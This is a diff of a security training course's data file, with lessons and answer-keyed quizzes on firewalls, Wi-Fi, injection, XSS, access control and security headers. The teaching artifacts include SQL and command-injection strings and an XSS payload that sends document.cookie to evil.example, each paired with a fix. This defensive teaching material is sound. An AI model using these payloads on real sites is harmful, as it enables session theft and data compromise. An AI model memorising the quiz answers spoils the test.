+        { q: "Why does WPA3-SAE resist offline dictionary attacks where WPA2-PSK does not?", o: ["SAE encrypts the passphrase with the AP's certificate before sending it", "SAE uses a Diffie-Hellman style exchange, so a captured handshake contains nothing an attacker can test guesses against offline", "SAE requires 802.1X authentication against a RADIUS server", "SAE mandates CCMP-256, which PSK networks cannot negotiate"], a: 1, why: "In WPA2-PSK, the 4-way handshake lets an attacker verify passphrase guesses offline; SAE's Dragonfly handshake binds each guess to an online exchange." },
+        { q: "Your guest network uses a PSK printed on the lobby wall. What is the realistic limit of that design?", o: ["Guests cannot reach the internet through the NAT gateway", "Anyone holding the passphrase can decrypt captured guest traffic and impersonate the network to other guests", "The AP cannot enforce client isolation when PSK is enabled", "PSK networks are limited to CCMP-128 and WEP fallback"], a: 1, why: "With a known PSK, a captured handshake yields the pairwise keys, and running your own AP with the same SSID is trivial. Client isolation and CCMP still work fine under PSK." },
+      ],
+    },
+
     ],
+
     challenge: [
-      { q: "Best default posture for a firewall ruleset?", o: ["Allow all, deny exceptions", "Deny all, allow by exception", "Allow LAN, deny WAN", "Stateless rules only"], a: 1, why: "Default-deny minimizes attack surface; every allowed flow is a documented decision." },
-      { q: "SPAN port monitoring is associated with deploying a(n)…", o: ["IPS", "IDS", "WAF", "Honeypot"], a: 1, why: "IDS needs a traffic copy — SPAN/TAP provides it without inline placement." },
-      { q: "The Target 2013 breach pivoted successfully because of…", o: ["Weak TLS ciphers", "A flat network allowing HVAC-vendor access to reach POS systems", "Broken DNS", "Unpatched browsers"], a: 1, why: "Vendor VPN + flat internal network = lateral movement to payment systems. Segmentation was the missing control." },
-      { q: "Which wireless standard resists offline dictionary attacks?", o: ["WEP", "WPA-TKIP", "WPA2-PSK", "WPA3-SAE"], a: 3, why: "SAE requires interaction per password guess — captures can't be cracked offline like WPA2 handshakes." },
-      { q: "Zero Trust primarily replaces the assumption that…", o: ["Encryption is strong", "Internal network traffic is trustworthy", "Users have laptops", "Firewalls are expensive"], a: 1, why: "Perimeter trust ('inside = safe') is the model Zero Trust kills — verify every request, inside or out." },
+      { q: "An nftables chain gets a new ban rule today, yet the banned IP still opens SSH sessions. Read the chain and say why.", ctx: `chain input { type filter hook input priority 0; policy accept;\n  tcp dport 22 accept\n  tcp dport 22 ip saddr @banlist drop   # added today\n}`, o: ["nftables sets are only evaluated at daemon restart", "The accept above matches first — first-match-wins shadows the new drop", "nftables requires policy drop before any drop rule can fire", "The rule needs a meta l4proto tcp statement to parse the address set"], a: 1, why: "Same first-match semantics as iptables: the blanket accept precedes the drop, so the ban never applies. Reorder or narrow the accept." },
+      { q: "A flat office /24 carries cardholder data, printers and guest laptops on one segment, and compliance flags it. Cheapest effective first step?", o: ["Buy a next-generation firewall and NAT all internal traffic", "Create a VLAN for cardholder systems and put an ACL-controlled L3 boundary in front of it", "Move the whole network to IPv6 link-local addressing", "Install host firewalls on the printers and guests only"], a: 1, why: "Segregate the sensitive zone and control the boundary — a VLAN plus an ACL'd L3 hop delivers most of the value without new hardware." },
+      { q: "Your Suricata box runs this rule and it fires constantly during a scan, but nothing is ever blocked. Which single change delivers prevention?", ctx: `alert tcp $EXTERNAL_NET any -&gt; $HOME_NET 445 (msg:"SMBv1 attempt"; content:"|ff|SMB"; sid:9001;)`, o: ["Raise the rule's priority to 1 and severity to 1", "Move the sensor inline (IPS mode) on the path to the file servers", "Add nocase; and depth:0; to the content match", "Increase eve.json output verbosity and enable filestore"], a: 1, why: "An alerting sensor detects; only an inline deployment can drop. Rule metadata changes ranking, not capability." },
+      { q: "A vendor IPsec tunnel builds, but traffic from vendor subnet 10.90.0.0/16 to your 10.30.0.0/16 never arrives. Most likely misconfiguration?", o: ["Mismatched ESP encryption algorithms between the gateways", "Traffic selectors on one or both ends omit 10.30.0.0/16 or 10.90.0.0/16", "IKE version mismatch preventing phase 1 completion", "NAT traversal disabled on the branch gateway"], a: 1, why: "An ESTABLISHED tunnel with no traffic is a selector problem — the INSTALLED line's subnets must cover both directions." },
+      { q: "Corporate Wi-Fi uses one WPA2-PSK shared with 400 staff, and a departing contractor knows it. Fastest durable fix?", o: ["Rotate the PSK monthly and email it to all staff", "Move to 802.1X/EAP with per-user credentials against RADIUS", "Enable MAC address filtering on the controllers", "Disable SSID broadcast and enable PMF"], a: 1, why: "Per-user credentials make leaver revocation instant. PSK rotation and MAC filtering are speed bumps, not controls." },
     ],
   },
-  /* ---------------- Module 6 ---------------- */
+
+  /* ---------------- webapp ---------------- */
   {
-    id: "webapp", title: "Web & Application Security", icon: "🕸️", tags: "owasp xss sqli csrf ssrf auth sessions headers",
-    blurb: "OWASP Top 10, injection, XSS, session attacks and secure coding — how apps get popped and how to stop it.",
+    id: "webapp", title: "Web & Application Security", code: "APP",
+    skill: "Read a request plus the code or template that handled it, and identify the injection, XSS or access-control flaw with the correct context-aware fix.",
+    blurb: "Injection, XSS, broken access control and the headers/CSRF work that closes them.",
+    tags: "owasp injection sqlinjection xss dom xss idor access control session csrf csp headers httponly samesite",
     subs: [
-      {
-        id: "injection", title: "OWASP & Injection Attacks", mins: 8, tag: "Top 10 #1-3",
-        content: `
-<p>The <strong>OWASP Top 10</strong> is the industry's consensus list of most critical web app risks. Recent editions lead with <strong>Broken Access Control</strong>, <strong>Cryptographic Failures</strong>, and <strong>Injection</strong>.</p>
-<p><strong>SQL injection</strong> — user input becomes SQL code. Classic: login form where the query is <code>SELECT * FROM users WHERE user='$u' AND pass='$p'</code>; input <code>' OR '1'='1</code> turns it into a tautology. Escalations: <code>UNION SELECT</code> to read other tables, error-based enumeration, blind/time-based (<code>'; WAITFOR DELAY '5'--</code>) exfiltration, and <code>xp_cmdshell</code> for full server takeover.</p>
-<p>The fix is <strong>parameterized queries / prepared statements</strong> — data never parsed as code. <strong>ORMs</strong> help but raw string concatenation in them reintroduces the hole. Second: <strong>input validation + least-privilege DB accounts</strong> (the app's DB user shouldn't own <code>DROP TABLE</code> rights).</p>
-<p>Siblings: <strong>command injection</strong> (<code>; cat /etc/passwd</code> in a field passed to <code>system()</code> — fix: avoid shells, use argument arrays), <strong>LDAP/XPath injection</strong>, <strong>template injection (SSTI)</strong>, <strong>SSRF</strong> (tricking the server into fetching attacker-chosen URLs — the pivot to cloud metadata credentials, as in Capital One 2019).</p>
-<div class="keypoint">Detection exercise you can run today: put a single quote in every search box and watch for SQL errors in responses — a five-minute triage that finds real bugs. Then check: every query parameterized? Every shell call an argument array?</div>
-<div class="warstory">Heartland Payment Systems (2008, 130M cards) started with SQL injection. It remains in the top causes of mega-breaches two decades after it was first documented — because it's cheap to fix and easy to forget.</div>`,
-        recall: "OWASP top 3: broken access control, crypto failures, injection. SQLi fix = parameterized queries (never string concat). Command injection fix = argument arrays, no shell. SSRF → metadata → cloud creds.",
-        quiz: [
-          { q: "The single most effective defense against SQL injection is…", o: ["Input length limits", "Parameterized queries (prepared statements)", "Hiding error messages", "WAF only"], a: 1, why: "Prepared statements separate code from data at the driver level — the input can never execute. WAFs and error-hiding are supplementary." },
-          { q: "Input like '; WAITFOR DELAY '5'-- in a parameter is characteristic of…", o: ["XSS", "Time-based blind SQL injection", "CSRF", "Directory traversal"], a: 1, why: "Delay payloads let attackers infer query results from response timing when no output or error is visible." },
-          { q: "SSRF becomes devastating in cloud environments because it can reach…", o: ["The developer's laptop", "Instance metadata endpoints that hand out IAM credentials", "The CDN", "The CI server only"], a: 1, why: "Metadata services (169.254.169.254) return role credentials to any code on the instance — SSRF turns into cloud account takeover." },
-        ],
+
+    {
+      id: "injection", title: "OWASP & injection attacks", mins: 7,
+      intro: `<p>Injection is untrusted input interpreted as code — SQL, OS commands, LDAP. One fix class covers it: keep data and code separated, preferably with parameterized statements whose escaping the driver owns. Input filters and string-replace helpers are fragile by comparison.</p>`,
+      artifact: {
+        caption: "POST /login + mysql general log + the fix",
+        type: "code",
+        body: `# WAF log — the request\nPOST /login   user=admin'-- -   pass=anything\n\n# mysql general log — what the vulnerable code executes\n<span class="hl">SELECT * FROM users WHERE user='admin'-- -' AND pass='anything'</span>\n<span class="cm"># the comment swallows the rest; row 1 (admin) authenticates</span>\n\n# the fix — PDO prepared statement\n$stmt = $db-&gt;prepare('SELECT * FROM users WHERE user = ? AND pass = ?');\n$stmt-&gt;execute([$user, $pass]);`,
+        notes: `<p><span class="an">Read</span>The payload closes the string early and comments out the predicate — the log shows the stray trailing quote <strong>inside the comment</strong>. The prepared version sends input as a bound value; the driver decides escaping, not string concatenation.</p>`,
       },
-      {
-        id: "xss", title: "Cross-Site Scripting (XSS)", mins: 7,
-        content: `
-<p>XSS = attacker's JavaScript running in <em>victims'</em> browsers under your site's origin. Three flavors:</p>
-<ul>
-<li><strong>Reflected</strong> — payload rides in the request (e.g., <code>?q=&lt;script&gt;...&lt;/script&gt;</code>) and is echoed back. Needs a crafted link; phishing delivers it.</li>
-<li><strong>Stored</strong> — payload persists (comment, profile bio) and fires for every viewer. The worst kind.</li>
-<li><strong>DOM-based</strong> — client-side JS writes untrusted data into the DOM (<code>innerHTML</code>, <code>document.write</code>); never touches the server.</li>
-</ul>
-<p>Why it matters: session cookie theft, keystroke logging, phishing overlays, key CSRF — XSS under your origin <em>is</em> you as far as the browser is concerned.</p>
-<p>Defense in order of importance: <strong>contextual output encoding</strong> (HTML-escape in HTML context, JS-escape in JS context, URL-encode in URLs), <strong>HTML sanitization</strong> for rich input (DOMPurify), <strong>Content-Security-Policy</strong> header to limit script sources, <strong>HttpOnly</strong> cookies so stolen cookies can't be read by JS, and prefer <code>textContent</code> over <code>innerHTML</code>.</p>
-<div class="keypoint">XSS vs CSRF, one line each: XSS makes the <em>browser</em> act (code runs in your origin); CSRF makes the <em>user</em> act (a forged request rides their session). XSS defeats CSRF tokens (it can read them); the reverse is not true.</div>
-<div class="warstory">The Samy MySpace worm (2005) was stored XSS: a profile payload that copied itself to every viewer's profile — one million friends in 20 hours, MySpace offline for cleanup. Every modern social platform bug class since is a variation.</div>`,
-        recall: "Reflected = in the request. Stored = persists (worst). DOM = client-side innerHTML. Fix: contextual encoding + sanitize + CSP + HttpOnly. XSS ≠ CSRF: code-in-browser vs forged-request.",
-        quiz: [
-          { q: "A malicious script saved in a comment field that fires for every reader is…", o: ["Reflected XSS", "Stored XSS", "DOM-based XSS", "CSRF"], a: 1, why: "It persists server-side and executes for all viewers — stored XSS, the most impactful variant." },
-          { q: "Why does HttpOnly help after an XSS bug exists?", o: ["It prevents the XSS", "It stops JavaScript from reading the session cookie, limiting theft", "It encrypts the page", "It blocks all scripts"], a: 1, why: "The XSS may still run, but exfiltrating the session cookie gets harder — damage containment, not prevention." },
-          { q: "Which CSP directive most directly reduces stored-XSS impact?", o: ["X-Frame-Options", "script-src restricting executable origins", "Referrer-Policy", "Cache-Control"], a: 1, why: "script-src limits which scripts may run, so injected inline/external payloads fail to execute — CSP as XSS seatbelt." },
-        ],
+      diagram: { title: "Same query, two construction paths", svg: `<svg viewBox="0 0 720 200" xmlns="http://www.w3.org/2000/svg"><rect x="20" y="70" width="140" height="44" fill="none" stroke="hsl(217 32% 30%)"/><text x="90" y="97" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="12">HTTP request</text><line x1="160" y1="92" x2="200" y2="70" stroke="hsl(217 32% 30%)"/><polygon points="200,70 189,71 194,79" fill="hsl(217 32% 30%)"/><rect x="200" y="30" width="210" height="50" fill="none" stroke="hsl(217 32% 30%)"/><text x="305" y="51" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="12">string concatenation</text><text x="305" y="69" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="11">user='admin'-- -'</text><rect x="200" y="110" width="210" height="50" fill="none" stroke="hsl(142 76% 36%)"/><text x="305" y="131" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="12">prepared statement</text><text x="305" y="149" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="11">user = ? (bound value)</text><line x1="410" y1="55" x2="470" y2="80" stroke="hsl(217 32% 30%)"/><polygon points="470,80 460,74 462,84" fill="hsl(217 32% 30%)"/><line x1="410" y1="135" x2="470" y2="104" stroke="hsl(217 32% 30%)"/><polygon points="470,104 462,100 461,110" fill="hsl(217 32% 30%)"/><rect x="470" y="70" width="150" height="44" fill="none" stroke="hsl(217 32% 30%)"/><text x="545" y="97" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="12">database</text></svg>` },
+      recall: `Injection = data interpreted as code. Prepared statements separate code from data at the driver level; concatenation cannot be rescued by filtering input.`,
+      quiz: [
+        { q: "In the artifact's mysql log line, why does the trailing quote from the payload not cause a syntax error?", o: ["MySQL strips unmatched quotes before parsing any statement", "The -- comment consumes it, along with the rest of the original predicate", "The database driver rewrites malformed queries before execution", "admin'-- - parses as a valid escaped identifier"], a: 1, why: "Everything after -- is a comment, including the leftover quote and the password predicate — that is exactly why the login succeeds." },
+        { q: "A teammate 'fixes' the login injection by replacing every single quote with two quotes in user input. What residual risk remains?", o: ["None — doubling quotes is the complete fix for SQL injection", "Numeric contexts and clauses like ORDER BY inject without any quotes, and context-specific escaping is fragile", "Prepared statements become slower than manual escaping", "The rewrite corrupts every legitimate password containing a quote"], a: 1, why: "Quote-doubling only covers string contexts; identifiers, numeric literals and ORDER BY positions have different injection shapes. Bind parameters instead." },
+        { q: "Which code path is still injectable despite the team 'using an ORM'?", o: ["Model.objects.filter(email=addr)", "$query-&gt;where('email', ':addr')", "$qb-&gt;raw('... WHERE name = ' . $name) — raw string building inside the ORM API", "cursor.execute('SELECT ... WHERE id = %s', (uid,))"], a: 2, why: "raw() passes the assembled string straight through; the other three bind parameters at the driver level." },
+      ],
+    },
+
+    {
+      id: "xss", title: "Cross-site scripting", mins: 6,
+      intro: `<p>XSS is injection into the page's own language: HTML or JavaScript. Reflected comes off the request, stored off the database, DOM-based off client-side sinks like <code>innerHTML</code>. The fix is context-aware output encoding — HTML-escaping text nodes does nothing for an attribute or a JS string context.</p>`,
+      artifact: {
+        caption: "GET /search?q=... + template + served response",
+        type: "log",
+        body: `GET /search?q=&lt;img src=x onerror=fetch('//evil.example/?c='+document.cookie)&gt;\n\n# results.php — the template\n<span class="err">&lt;p&gt;Results for: &lt;?php echo $_GET['q']; ?&gt;&lt;/p&gt;</span>\n<span class="hl">&lt;p&gt;Results for: &lt;?php echo htmlspecialchars($_GET['q'], ENT_QUOTES); ?&gt;&lt;/p&gt;  # fix</span>\n\n# response body actually served (vulnerable version)\n&lt;p&gt;Results for: &lt;img src=x onerror=fetch('//evil.example/?c='+document.cookie)&gt;&lt;/p&gt;`,
+        notes: `<p><span class="an">Read</span>The browser parses the echoed payload as markup because the server never encoded it — the <code>onerror</code> handler runs as page JavaScript with the victim's origin and cookies. <code>htmlspecialchars</code> fixes the HTML-text context; attribute and <code>innerHTML</code> sinks need their own encodings.</p>`,
       },
-      {
-        id: "authz", title: "Broken Access Control & Session Attacks", mins: 7,
-        content: `
-<p><strong>Broken access control</strong> is OWASP's #1 — and the most misunderstood. Authentication says who you are; authorization decides what you may touch. The bugs live in the gap:</p>
-<ul>
-<li><strong>IDOR</strong> (Insecure Direct Object Reference): <code>GET /invoice/1042</code> — change to 1041 and read someone else's invoice because the server never checked ownership.</li>
-<li><strong>Missing function-level checks</strong>: the admin button is hidden in the UI, but <code>/api/admin/deleteUser</code> works for anyone who calls it directly.</li>
-<li><strong>Privilege escalation</strong> via parameter tampering: <code>role=user</code> → <code>role=admin</code> in a client-trusted field.</li>
-</ul>
-<p>Fixes: enforce authorization <em>server-side per object</em> (does user X own object Y?), deny by default, use indirect references (UUIDs help, but are <em>not</em> the control — the check is), and test with two accounts.</p>
-<p><strong>Session attacks</strong>: <strong>session fixation</strong> (set the victim's session ID before login), <strong>session hijacking</strong> (steal the cookie — XSS, network, logs), weak session IDs (predictable). Countermeasures: regenerate the session ID at login, <code>Secure</code> + <code>HttpOnly</code> + <code>SameSite</code> cookies, short timeouts, and server-side session revocation on logout.</p>
-<div class="keypoint">The two-account test finds most access-control bugs: create user A and user B, log in as A, and request every B-owned object ID you can find. Any 200 response is a finding. This is exactly what bug-bounty hunters automate.</div>
-<div class="warstory">IDOR bug bounties routinely pay four figures for a one-parameter change — <code>/api/v1/statements?account=12345</code> returning other customers' data because only authentication, never per-object authorization, was implemented.</div>`,
-        recall: "AuthN = who. AuthZ = what, enforced server-side per object. IDOR = missing ownership check. Fix: deny by default, test with 2 accounts. Sessions: rotate ID at login, Secure+HttpOnly+SameSite, revoke on logout.",
-        quiz: [
-          { q: "GET /orders/8821 returns another user's order. What's missing?", o: ["Input validation", "Per-object server-side authorization (ownership check)", "TLS", "Rate limiting"], a: 1, why: "Authentication succeeded; the server never verified the requester owns that object — the definition of IDOR." },
-          { q: "Why must session IDs regenerate at login?", o: ["Faster login", "To prevent session fixation — pre-set IDs becoming authenticated", "Cookie size", "DNS caching"], a: 1, why: "If an attacker plants a known session ID and the victim logs in with it, the attacker inherits the session — rotation kills the trick." },
-          { q: "Hiding admin links in the UI but leaving /api/admin unprotected is…", o: ["Secure by obscurity that works", "Missing function-level authorization", "A CSRF issue", "A logging gap"], a: 1, why: "Attackers call endpoints directly; every privileged function needs its own server-side check." },
-        ],
+      diagram: { title: "Reflected XSS round trip", svg: `<svg viewBox="0 0 720 160" xmlns="http://www.w3.org/2000/svg"><rect x="20" y="60" width="140" height="44" fill="none" stroke="hsl(217 32% 30%)"/><text x="90" y="87" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="12">victim opens link</text><line x1="160" y1="82" x2="200" y2="82" stroke="hsl(217 32% 30%)"/><polygon points="200,82 190,77 190,87" fill="hsl(217 32% 30%)"/><rect x="200" y="50" width="180" height="64" fill="none" stroke="hsl(142 76% 36%)"/><text x="290" y="76" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="12">server echoes q</text><text x="290" y="96" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="11">unescaped into HTML</text><line x1="380" y1="82" x2="420" y2="82" stroke="hsl(217 32% 30%)"/><polygon points="420,82 410,77 410,87" fill="hsl(217 32% 30%)"/><rect x="420" y="60" width="130" height="44" fill="none" stroke="hsl(217 32% 30%)"/><text x="485" y="87" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="12">browser runs JS</text><line x1="550" y1="82" x2="590" y2="82" stroke="hsl(217 32% 30%)"/><polygon points="590,82 580,77 580,87" fill="hsl(217 32% 30%)"/><rect x="590" y="60" width="110" height="44" fill="none" stroke="hsl(217 32% 30%)"/><text x="645" y="87" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="12">cookie exfil</text></svg>` },
+      recall: `XSS = attacker JavaScript in the victim's origin. Encode by output context; HttpOnly limits cookie theft but not session actions; CSP script-src limits the blast radius.`,
+      quiz: [
+        { q: "How does the artifact's fix line change the page when the payload arrives?", o: ["The img tag still executes but the fetch is blocked by same-origin policy", "The payload renders as literal text — &lt;img ...&gt; appears on screen instead of becoming an element", "The cookie header is stripped from the response before rendering", "The query string is rejected with a 400 before the template runs"], a: 1, why: "htmlspecialchars turns &lt; into &lt;lt; in the HTML source, so the browser shows text instead of creating an element with a handler." },
+        { q: "Setting HttpOnly on the session cookie: what changes about this payload's impact?", o: ["The fetch cannot fire — onerror requires cookie access", "document.cookie no longer returns the session ID, but the script can still act as the user from within the page", "The browser stops executing scripts in the response body", "HttpOnly prevents the payload from being reflected at all"], a: 1, why: "HttpOnly hides the cookie from JS, but same-origin script can still issue authenticated requests — the session is usable without being readable." },
+        { q: "An audit finds document.getElementById('out').innerHTML = new URLSearchParams(location.search).get('name') in the app. Best fix?", o: ["Escape the value with htmlspecialchars before assigning it", "Assign to textContent instead, or sanitize only if HTML is genuinely required", "Add the app's domain to the CSP connect-src directive", "Move the script tag to the end of the body element"], a: 1, why: "textContent cannot create elements, killing the sink; server-side HTML-escaping is the wrong tool for a DOM-XSS sink, and connect-src governs outbound requests, not injection." },
+      ],
+    },
+
+    {
+      id: "authz", title: "Broken access control & session attacks", mins: 7,
+      intro: `<p>Access control fails when the server trusts identifiers the client controls — object IDs, role flags, hidden URLs — or when session tokens are predictable or stealable. The rule: authenticate the user, then authorize the <strong>object</strong>, server-side, on every request.</p>`,
+      artifact: {
+        caption: "invoice API (Flask) + access.log",
+        type: "code",
+        body: `@app.route('/api/invoice/&lt;int:inv_id&gt;')\n@login_required\ndef get_invoice(inv_id):\n    inv = db.session.get(Invoice, inv_id)   <span class="err"># loads any row: no owner check</span>\n    return jsonify(inv.to_dict())\n\n# access.log — same session, 90 seconds apart\n"GET /api/invoice/1041 HTTP/1.1" 200   <span class="cm"># own invoice</span>\n<span class="hl">"GET /api/invoice/1042 HTTP/1.1" 200   # another tenant's invoice — IDOR</span>\n"GET /api/invoice/1043 HTTP/1.1" 200\n\n# fix: scope the query itself, don't post-filter\ninv = Invoice.query.filter_by(id=inv_id, org_id=g.user.org_id).first_or_404()`,
+        notes: `<p><span class="an">Read</span>The endpoint authenticates but never authorizes: <code>db.session.get()</code> returns any tenant's row. The fix moves ownership <strong>into the query</strong>, so a foreign ID 404s instead of loading-and-filtering.</p>`,
       },
-      {
-        id: "hardening", title: "Secure Headers, CSRF & Secure Coding", mins: 7,
-        content: `
-<p><strong>CSRF</strong>: a forged cross-site request rides the victim's ambient cookie session — e.g., an <code>&lt;img src="https://bank.com/transfer?to=attacker&amt=500"&gt;</code> on a third-party page. Defenses: <strong>per-session CSRF token</strong> in forms (server validates), <strong>SameSite=Lax/Strict cookies</strong> (modern default that kills most of it), checking <code>Origin</code>/<code>Referer</code>, and requiring re-authentication for sensitive actions.</p>
-<p>Security headers, the cheap win of the trade:</p>
-<ul>
-<li><code>Content-Security-Policy</code> — restricts script/style/img sources (XSS seatbelt).</li>
-<li><code>Strict-Transport-Security</code> — forces HTTPS (anti-downgrade).</li>
-<li><code>X-Content-Type-Options: nosniff</code> — stops MIME confusion.</li>
-<li><code>X-Frame-Options</code> / <code>frame-ancestors</code> — anti-clickjacking.</li>
-<li><code>Referrer-Policy</code> — limits token/URL leakage.</li>
-</ul>
-<p><strong>Secure SDLC</strong> bakes this in early: threat modeling at design, SAST (static analysis) in the pipeline, SCA (Software Composition Analysis) for dependency CVEs, DAST against the running app, code review, and secrets scanning. Shifting left costs 10× less than fixing in production.</p>
-<div class="keypoint">Dependency risk is app risk: <code>npm audit</code>/<code>pip-audit</code> weekly, pin versions, and watch for typosquatting packages. Most modern applications are ~90% third-party code — the Log4Shell class of incident starts in a dependency tree, not your git repo.</div>
-<div class="warstory">Clickjacking: an invisible iframe stacks a 'Delete my account' button under a 'Win a prize' click. One <code>X-Frame-Options: DENY</code> header — a one-line change — closed a whole attack class that real sites shipped vulnerable for years.</div>`,
-        recall: "CSRF fix: tokens + SameSite cookies + Origin check. Headers: CSP, HSTS, nosniff, X-Frame-Options, Referrer-Policy. Shift left: threat model → SAST → SCA → DAST. Dependencies = your code.",
-        quiz: [
-          { q: "SameSite=Lax cookie attribute primarily mitigates…", o: ["XSS", "CSRF from cross-site POSTs", "SQL injection", "Clickjacking"], a: 1, why: "Lax blocks cookies on cross-site POST requests — most CSRF. (GET navigations still send them, hence tokens for state changes.)" },
-          { q: "Which header prevents your page being framed for clickjacking?", o: ["CSP nonce", "X-Frame-Options: DENY (or CSP frame-ancestors)", "Strict-Transport-Security", "X-Content-Type-Options"], a: 1, why: "Framing controls decide who may embed your page — clickjacking needs an iframe." },
-          { q: "SCA tools in a CI pipeline check for…", o: ["Code style", "Known CVEs in third-party dependencies", "Test coverage", "Load performance"], a: 1, why: "Software Composition Analysis maps your dependency tree against vulnerability databases — the Log4Shell detector." },
-        ],
+      recall: `Authorization is per-object, per-request, server-side. Predictable or missing session bindings turn a single phish into account takeover; client-side checks are UX, not security.`,
+      quiz: [
+        { q: "Which property of the access.log excerpt distinguishes IDOR from normal use?", o: ["Three requests in 90 seconds exceed the API rate limit", "Sequential invoice IDs returned 200 to a session that owns only one of them", "The requests arrived over HTTP/1.1 rather than HTTP/2", "Status 200 proves the session was fully authenticated"], a: 1, why: "Walking sequential IDs with 200s is the IDOR signature; rate limits and protocol versions say nothing about ownership." },
+        { q: "A web app issues session IDs by incrementing a counter at login. What is the concrete attack?", o: ["CSRF forces the counter to roll back between logins", "An attacker predicts or enumerates other users' session IDs and hijacks those sessions directly", "The session store grows unbounded and exhausts memory", "TLS termination strips the session cookie from forwarded requests"], a: 1, why: "Predictable identifiers make session hijacking an enumeration exercise; use a CSPRNG with sufficient entropy." },
+        { q: "Where must the 'may this role do this' decision live?", o: ["In the JavaScript SPA, checked before each route change to save round trips", "Server-side on every request; client-side checks are UX, not security", "In a signed JWT claim, since signatures cannot be forged", "In the reverse proxy, keyed on the session cookie's first byte"], a: 1, why: "Anything evaluated only in the browser can be bypassed by calling the API directly; signed claims still require server-side evaluation of who may do what." },
+      ],
+    },
+
+    {
+      id: "hardening", title: "Secure headers, CSRF & secure coding", mins: 6,
+      intro: `<p>Response headers are cheap, durable controls: CSP constrains script sources, HSTS forces HTTPS, cookie attributes bind sessions to TLS and same-site requests. CSRF is the server-side complement — state-changing endpoints must verify intent, not just receive a cookie.</p>`,
+      artifact: {
+        caption: "curl -sI https://app.corp.io",
+        type: "terminal",
+        body: `HTTP/1.1 200 OK\nServer: nginx/1.18.0\nX-Powered-By: PHP/7.4.3\nSet-Cookie: sid=b31f...; Path=/\n<span class="hl">Content-Security-Policy: default-src 'self'; script-src 'self' 'unsafe-inline'</span>\nX-Frame-Options: SAMEORIGIN\n<span class="err">Strict-Transport-Security: max-age=0</span>`,
+        notes: `<p><span class="an">Read</span>Three findings: the session cookie lacks <code>Secure; HttpOnly; SameSite</code>; <code>'unsafe-inline'</code> defeats most of CSP's XSS value; and <code>max-age=0</code> tells browsers to <strong>drop</strong> their HSTS state — the opposite of enforcing it. The version headers just widen recon.</p>`,
       },
+      recall: `Headers: CSP with nonces, HSTS with real max-age, cookies with Secure/HttpOnly/SameSite. CSRF: per-session unpredictable tokens on state-changing requests.`,
+      quiz: [
+        { q: "In the artifact response, which single header change most reduces XSS impact for this app?", o: ["Remove the Server and X-Powered-By headers to hide versions", "Replace 'unsafe-inline' with nonces or hashes in the script-src directive", "Switch X-Frame-Options from SAMEORIGIN to DENY", "Raise the HSTS max-age from 0 to 31536000"], a: 1, why: "With 'unsafe-inline', any injected inline script executes; nonces/hashes block it while keeping the framework working. The other changes help other problems." },
+        { q: "The session cookie is set with SameSite=None; Secure and /transfer has no CSRF token. Which attack works?", o: ["A page on another origin can POST to /transfer while the victim's browser attaches the session cookie", "The attacker reads the transfer confirmation page cross-origin from their own site", "The attacker brute-forces the sid value offline from captured traffic", "The attacker downgrades the connection to HTTP and replays the cookie"], a: 0, why: "SameSite=None sends the cookie on all cross-site requests, so forged form posts carry full authentication — exactly what a token defends against." },
+        { q: "A teammate proposes replacing CSRF tokens with a check that the Origin header equals the app's domain. Why is the token stronger?", o: ["Tokens are encrypted; Origin headers are transmitted in plaintext", "Origin can be absent on some requests and is client-controlled; an unpredictable per-session token cannot be forged cross-site", "Tokens travel in the URL so intermediaries can verify them", "Origin checks fail behind CDNs that rewrite headers"], a: 1, why: "Origin is attacker-influenced and not always present; a cryptographically random token bound to the session is unguessable from another origin." },
+      ],
+    },
+
     ],
+
     challenge: [
-      { q: "Which input is most dangerous echoed unescaped into HTML?", o: ["A number from the database", "User-supplied comment text", "A server constant", "An HTTPS URL from config"], a: 1, why: "Untrusted user input in HTML without encoding = XSS. All others are trusted values." },
-      { q: "Parameterized queries prevent SQLi because…", o: ["They validate input types", "Data is bound separately from the SQL structure and never parsed as code", "They escape quotes manually", "They use stored procedures"], a: 1, why: "The driver sends the query skeleton and parameters separately — input can't change the query's structure." },
-      { q: "Changing ?account=1042 to 1041 and seeing another customer's data is…", o: ["Reflected XSS", "IDOR / broken access control", "Session fixation", "DNS rebinding"], a: 1, why: "Direct object reference without an ownership check — OWASP #1." },
-      { q: "The cookie flags combination for a session cookie should include…", o: ["Secure; HttpOnly; SameSite", "Public; Shared", "Cache-Control: no-store only", "Domain=*"], a: 0, why: "Secure (HTTPS only), HttpOnly (no JS read), SameSite (CSRF mitigation) — the standard triple." },
-      { q: "'Shift left' in secure SDLC means…", o: ["Deploying more firewalls", "Integrating security earlier — design reviews, SAST in the pipeline", "Moving servers left in the rack", "Testing only after release"], a: 1, why: "Finding issues at design/code time costs far less than production incidents — security as a pipeline stage, not a launch gate." },
+      { q: "POST /api/search with a q of '; DROP TABLE logs;-- returns 500, yet the logs table survives and the app builds queries by concatenation. Best reading of the 500?", o: ["The DROP TABLE executed silently and the 500 is a cache miss", "Most drivers send one statement per query() call, so the batch failed — but the error-based response still confirms injection", "The WAF blocked the payload after rewriting it", "The logs table is read-only for the application user"], a: 1, why: "Stacked queries often fail under single-statement APIs — the error itself is the injection oracle. Fix with parameter binding regardless." },
+      { q: "Stored XSS via a user-profile bio renders on every visitor's profile page. Which combination fixes it durably?", o: ["Strip all angle brackets from the bio at input time", "Context-aware output encoding on render, plus CSP with nonces and HttpOnly cookies as the backstop", "Sanitize on input only and trust the database thereafter", "HTML-escape the value once before storing it in the database"], a: 1, why: "Encode at the output context (that is where the vulnerability lives) and use CSP/HttpOnly as defense in depth. Input stripping corrupts data and misses other sinks." },
